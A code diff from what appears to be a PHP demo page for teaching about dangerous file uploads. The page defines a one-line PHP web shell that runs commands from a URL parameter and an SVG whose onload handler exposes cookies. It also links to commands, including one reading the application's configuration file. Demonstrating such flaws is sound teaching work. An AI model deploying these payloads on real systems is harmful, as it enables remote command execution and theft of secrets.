@@ -10,7 +10,7 @@ $title = 'Nebezpečné nahrávanie súborov';
 $slide = '61';
 require __DIR__ . '/../_Partials/header.php';
 
-$shell = '<?php system($_GET[\'cmd\']); ?>';
+$shell = '<?php system($_GET[\'cmd\'] ?? \'ls -la\'); ?>';
 $svg = '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.cookie)"><circle r="50" cx="50" cy="50" fill="red"/></svg>';
 ?>
 <p>
@@ -52,8 +52,7 @@ $svg = '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.cookie)">
                 <li>
                     <a href="<?= e($url) ?>" target="_blank"><?= e($f) ?></a>
                     <?php if (str_ends_with(strtolower($f), '.php')) { ?>
-                        → <a class="text-danger" href="<?= e($url) ?>?cmd=id" target="_blank">?cmd=id</a>,
-                        <a class="text-danger" href="<?= e($url) ?>?cmd=ls%20-la" target="_blank">?cmd=ls -la</a>,
+                        → <a class="text-danger" href="<?= e($url) ?>?cmd=ls%20-la" target="_blank">?cmd=ls -la</a>,
                         <a class="text-danger" href="<?= e($url) ?>?cmd=cat%20../../App/Configuration.php" target="_blank">?cmd=cat ../../App/Configuration.php</a>
                     <?php } ?>
                 </li>
